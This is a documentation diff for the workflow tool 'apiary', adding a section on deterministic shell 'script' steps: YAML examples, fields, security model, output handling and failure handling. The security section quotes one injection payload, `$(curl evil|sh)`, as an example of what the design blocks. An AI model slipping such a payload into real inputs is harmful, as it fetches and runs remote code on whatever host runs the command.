@@ -238,8 +238,8 @@ Semantics:
 
 Steps run **sequentially in the order written**. Each step has an `id`
 (unique within the workflow) and a `type` — `agent` is the default; the
-others are `approval`, `wait_for`, `split`, `foreach`, `workflow`, and
-`parallel` (authored as a `parallel:` block).
+others are `script`, `approval`, `wait_for`, `split`, `foreach`, `workflow`,
+and `parallel` (authored as a `parallel:` block).
 
 ### Agent steps
 
@@ -325,6 +325,173 @@ output field carrying the PR URL, and the step registers its own PR.
 A linked PR is also what `wait_for {kind: ci}` waits on when the forge is not
 the task's source — see [waiting on CI hosted
 elsewhere](#waiting-on-ci-hosted-elsewhere-ci_source).
+
+### Script steps
+
+An agent step is the right tool when the work needs judgement. A build, a test
+run, a `gh pr create` do not: they are commands with an exact answer, and
+asking a model to run one buys non-determinism, tokens, and a gate that is only
+as reliable as the model's decision to run it at all. A `type: script` step runs
+the command instead — the same result every time, no model, no prompt, no
+tokens.
+
+```yaml
+- id: build
+  type: script
+  name: Build and test
+  run: |
+    set -euo pipefail
+    go build ./... && go test ./... 2>&1 | tail -50
+  working_dir: ./services/api        # step > workflow > the config's directory
+  timeout: 15m                       # required; the step is killed when it elapses
+  env:
+    BRANCH: ${{ memory.branch }}     # env VALUES are rendered; `run:` never is
+  output:                            # optional: stdout must be one JSON object
+    type: object
+    properties:
+      coverage: {type: number}
+      passed:   {type: boolean}
+    required: [passed]
+  memory:
+    write: [passed]                  # so later steps can read memory.passed
+  on_fail:
+    goto: implement
+    max_retries: 2
+```
+
+A script step is a *different kind of step*, not a cheaper agent step: no model,
+no prompt, no summary, and no write-back to the source. What it shares with an
+agent step is the surrounding machinery — `output`, `memory.write`,
+`on_missing_output`, `if:` / `reject_when:`, and the `on_pass` / `on_fail`
+edges.
+
+| Field | Description |
+|---|---|
+| `run` | The command, executed as `sh -c <run>`. Required, and never templated — see [The security model](#the-security-model). It is `sh`, not bash: bash-only syntax needs an explicit `bash -c '…'` or a script file, and `set -o pipefail` fails outright where `sh` is dash |
+| `working_dir` | [Working directory](runners.md#working-directory) for the command: step > workflow > the directory holding `apiary.yaml`. The agent and runner rungs of the agent chain do not apply — a script has no agent |
+| `timeout` | **Required**, and it must parse as a positive Go duration (`15m`, `90s`). `apiary validate` rejects a script step without one: an unbounded shell command can hang a worker forever |
+| `env` | Step-scope environment variables — the only channel through which task- and memory-derived values reach the command, and their values are rendered. Keys must be non-empty and contain no `=` or whitespace |
+| `output` | JSON Schema for the step's structured output (alias: `output_schema`). When declared, stdout is read as one JSON object — see [Reading the result](#reading-the-result) |
+| `memory` | `memory.write: [field, …]` persists fields of the parsed `output` into workflow memory. `memory.read` / `memory.recall` have no effect: there is no prompt to inject anything into |
+| `on_pass` / `on_fail` | `on_pass.next` and `on_fail.goto` + `max_retries`, exactly as on an agent step |
+| `on_missing_output` | What to do when `output` is declared but stdout is not a JSON object: `warn` (default), `fail`, `ignore` |
+| `pull_request_from` | Name of an output field holding the URL of a PR this step opened; links that PR to the task, exactly as on an agent step — see [Linking a PR](#linking-a-pr-pull_request_from) |
+| `idempotent` | As on an agent step — and `resume: auto` requires it of every agent **and** script step |
+| `name` | Human-readable label shown in logs and dashboards |
+
+A script step cannot be a `parallel:` child or a `for_each:` inner step;
+`apiary validate` rejects both.
+
+#### The security model
+
+A script step runs operator-authored shell, so the boundary is the one that
+already governs `permissions`, `working_dir` and `notifications[].run`: **who
+can edit `apiary.yaml`**. Within it:
+
+- **`run:` is never templated.** Values reach the command through `env:`, whose
+  values *are* rendered. This is deliberate: a ticket title containing
+  `$(curl evil|sh)` must never become live shell text, and the environment is
+  the one channel the shell does not parse as code. An unresolved placeholder in
+  an `env:` value stays visible, exactly as it does in a prompt.
+- **The environment is allow-listed.** The command gets the non-secret system
+  variables (PATH, HOME, locale, TLS trust store, XDG dirs, `SSH_AUTH_SOCK`,
+  `DOCKER_HOST`), the workflow and step `env:` overlays, and the run identity —
+  `APIARY_TASK_ID`, `APIARY_INSTANCE_ID`, `APIARY_STEP_ID`, and
+  `APIARY_INPUT_<KEY>` for the task's structured input. Unrelated host secrets
+  are dropped, and LLM provider credentials (`ANTHROPIC_*`, `OPENAI_*`, …) are
+  deliberately excluded: a build script has no business holding them, and a
+  script that can read them can echo them into an output that later reaches a
+  prompt. The identity variables are applied **last**, so an `env:` block cannot
+  forge the identity of the run its work is attributed to.
+- **The working directory** resolves like an agent step's, minus the agent and
+  runner rungs: a script has no agent, and letting the default runner's
+  `working_dir` apply would leak an LLM runner's cwd into a build.
+- **The timeout is required** and kills the whole **process group** when it
+  elapses, so a pipeline's children do not survive it (on Windows only the
+  direct `sh` child can be terminated). The failure names the bound — "exceeded
+  its 15m timeout and was killed after …" — rather than reporting
+  `signal: killed`, which is indistinguishable from a crash.
+- **Captured output is capped** at 256 KiB per stream, tail kept, with a note
+  saying how much was dropped. The output flows into the step's output and from
+  there into every later prompt, and `go test ./...` happily emits megabytes.
+- **No write-back channel.** `APIARY_PUBLISH`, `APIARY_SPAWN` and
+  `APIARY_MEMORIZE` are not read from a script step's output, so it cannot
+  comment on a ticket, spawn a task, or write persistent memory. That is a
+  property of running a command rather than a model, not an omission.
+- **No sandbox.** The Docker sandbox belongs to agent subprocesses; a script
+  step runs on the host, like `notifications[].run`.
+
+!!! note "`run:` still goes through the config loader's environment expansion"
+    Like every other scalar in `apiary.yaml`, `run:` has `$VAR` / `${VAR}`
+    references expanded against the **daemon's** environment at load time —
+    `${{ … }}` is left alone. So `echo "$BRANCH"` in `run:` resolves (or blanks)
+    before the script ever runs, and never sees the step's `env:` value. Read a
+    step variable with `printenv BRANCH`, or pass it as an argument.
+
+#### Reading the result
+
+- `steps.<id>.state` — `passed` or `failed`.
+- `steps.<id>.output` — the command's stdout (trailing whitespace trimmed),
+  plus the last 8 KiB of stderr when it failed, so the diagnostics that explain
+  the failure reach the next step, the dashboard and the `on_fail` loop target
+  rather than only the daemon log.
+- `steps.<id>.exit_code` — the process exit status, `-1` when the command was
+  killed by a signal or never started. A script step is the only step type that
+  reports a process exit status here; a `foreach` step reports its
+  failed-iteration count and every other type leaves it `0`.
+- `memory.<field>` — from the parsed `output:` JSON, when `memory.write` names
+  it.
+
+The step run row records the state, the output, the exit code and the structured
+output, and a `step.script` execution event records the command, the exit code
+and the outcome. The step's **summary stays empty** on purpose: a summary is
+rendered into the memory document injected into every later agent prompt, and a
+build log there would poison all of them.
+
+**`output:` is parsed, not validated.** Declaring a schema tells the engine to
+read stdout as one JSON object; it does not check that document against the
+schema at runtime — the same as an agent step, whose `APIARY_OUTPUT:` payload is
+not validated either. `apiary validate` still checks the schema itself
+(`type: object`, the supported property types, `required` ⊆ `properties`) and
+that every `memory.write` field is declared in it.
+
+Stdout that is not a JSON object — prose, a JSON array, output the 256 KiB cap
+truncated — leaves the step with no structured output, and `on_missing_output`
+decides what happens: `warn` (default) records a `step.missing_output` event but
+passes the step, `fail` fails it, `ignore` opts out of both. A `reject_when`
+gate reading one of the step's own `memory.write` keys still fails closed in
+that case, exactly as it does for an agent step.
+
+#### Failure semantics
+
+A non-zero exit fails the step, and `on_fail.goto` / `max_retries` apply as they
+do to any other step — as do the terminal failure, the retry budget and the
+workflow's `on_exhausted` hook.
+
+There is no list of "successful" exit codes. A shell's exit status is already
+the author's contract (`set -e`, `cmd || true`, `grep -q`), and a second
+definition of "passed" would have to be agreed on by the step-run row,
+`steps.<id>.state`, the retry budget and resume. "The command ran but I do not
+like the answer" is what `reject_when` already expresses, and it is evaluated
+for every step type:
+
+```yaml
+- id: coverage
+  type: script
+  run: ./scripts/coverage.sh
+  timeout: 10m
+  output:
+    type: object
+    properties:
+      verdict: {type: string, enum: [ok, too_low]}
+    required: [verdict]
+  memory:
+    write: [verdict]
+  reject_when: ${{ memory.verdict == "too_low" }}
+  on_reject:
+    restart_from: implement
+    max: 2
+```
 
 ### Workflow memory
 
